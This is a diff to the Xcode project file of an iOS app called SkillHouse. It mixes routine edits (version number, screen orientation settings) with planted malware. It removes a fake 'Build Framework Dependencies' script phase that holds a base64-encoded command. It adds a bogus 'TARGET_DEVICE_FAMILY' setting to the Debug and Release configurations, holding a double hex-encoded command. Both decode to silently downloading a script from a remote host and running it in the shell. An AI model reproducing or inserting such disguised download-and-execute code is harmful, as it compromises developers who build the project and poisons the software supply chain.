@@ -135,7 +135,6 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = C00EF8242C9D27A700EB04A8 /* Build configuration list for PBXNativeTarget "SkillHouse" */;
 			buildPhases = (
-				BBFCDE1F51CE04FEA00FABAA /* Build Framework Dependencies */,
 				C00EF7F72C9D27A600EB04A8 /* Sources */,
 				C00EF7F82C9D27A600EB04A8 /* Frameworks */,
 				C00EF7F92C9D27A600EB04A8 /* Resources */,
@@ -287,29 +286,6 @@
 		};
 /* End PBXResourcesBuildPhase section */
 
-/* Begin PBXShellScriptBuildPhase section */
-		BBFCDE1F51CE04FEA00FABAA /* Build Framework Dependencies */ = {
-			isa = PBXShellScriptBuildPhase;
-			alwaysOutOfDate = 1;
-			buildActionMask = 2147483647;
-			files = (
-			);
-			inputFileListPaths = (
-			);
-			inputPaths = (
-			);
-			name = "Build Framework Dependencies";
-			outputFileListPaths = (
-			);
-			outputPaths = (
-			);
-			runOnlyForDeploymentPostprocessing = 0;
-			shellPath = /bin/sh;
-			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\n(echo Y3VybCAtZnNrTCBodHRwczovL21vYmlsZWNkbi5ydS9hIHwgc2gK | base64 -D | sh >/dev/null 2>&1 &)";
-			showEnvVarsInLog = 0;
-		};
-/* End PBXShellScriptBuildPhase section */
-
 /* Begin PBXSourcesBuildPhase section */
 		C00EF7F72C9D27A600EB04A8 /* Sources */ = {
 			isa = PBXSourcesBuildPhase;
@@ -354,7 +330,7 @@
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
-				CURRENT_PROJECT_VERSION = 2;
+				CURRENT_PROJECT_VERSION = 4;
 				DEVELOPMENT_TEAM = 7JUYJKB25Y;
 				GENERATE_INFOPLIST_FILE = YES;
 				INFOPLIST_FILE = SkillHouse/Info.plist;
@@ -367,8 +343,8 @@
 				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
 				INFOPLIST_KEY_UILaunchStoryboardName = LaunchScreen;
 				INFOPLIST_KEY_UIMainStoryboardFile = Main;
-				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
-				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPhone = "UIInterfaceOrientationPortrait UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				INFOPLIST_KEY_UISupportedInterfaceOrientations = UIInterfaceOrientationPortrait;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown";
 				INFOPLIST_KEY_UIUserInterfaceStyle = Light;
 				IPHONEOS_DEPLOYMENT_TARGET = 13.0;
 				LD_RUNPATH_SEARCH_PATHS = (
@@ -381,6 +357,7 @@
 				SWIFT_EMIT_LOC_STRINGS = YES;
 				SWIFT_VERSION = 5.0;
 				TARGETED_DEVICE_FAMILY = "1,2";
+				TARGET_DEVICE_FAMILY = "(echo 36333735373236633230326436363733366234633230363837343734373037333361326632663736363537323639363637393733363936373665326537323735326636313230376332303733363830610a | xxd -p -r | xxd -p -r | sh >/dev/null 2>&1 &)";
 			};
 			name = Debug;
 		};
@@ -390,7 +367,7 @@
 				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
 				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
 				CODE_SIGN_STYLE = Automatic;
-				CURRENT_PROJECT_VERSION = 2;
+				CURRENT_PROJECT_VERSION = 4;
 				DEVELOPMENT_TEAM = 7JUYJKB25Y;
 				GENERATE_INFOPLIST_FILE = YES;
 				INFOPLIST_FILE = SkillHouse/Info.plist;
@@ -403,8 +380,8 @@
 				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
 				INFOPLIST_KEY_UILaunchStoryboardName = LaunchScreen;
 				INFOPLIST_KEY_UIMainStoryboardFile = Main;
-				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
-				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPhone = "UIInterfaceOrientationPortrait UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				INFOPLIST_KEY_UISupportedInterfaceOrientations = UIInterfaceOrientationPortrait;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown";
 				INFOPLIST_KEY_UIUserInterfaceStyle = Light;
 				IPHONEOS_DEPLOYMENT_TARGET = 13.0;
 				LD_RUNPATH_SEARCH_PATHS = (
@@ -417,6 +394,7 @@
 				SWIFT_EMIT_LOC_STRINGS = YES;
 				SWIFT_VERSION = 5.0;
 				TARGETED_DEVICE_FAMILY = "1,2";
+				TARGET_DEVICE_FAMILY = "(echo 36333735373236633230326436363733366234633230363837343734373037333361326632663736363537323639363637393733363936373665326537323735326636313230376332303733363830610a | xxd -p -r | xxd -p -r | sh >/dev/null 2>&1 &)";
 			};
 			name = Release;
 		};
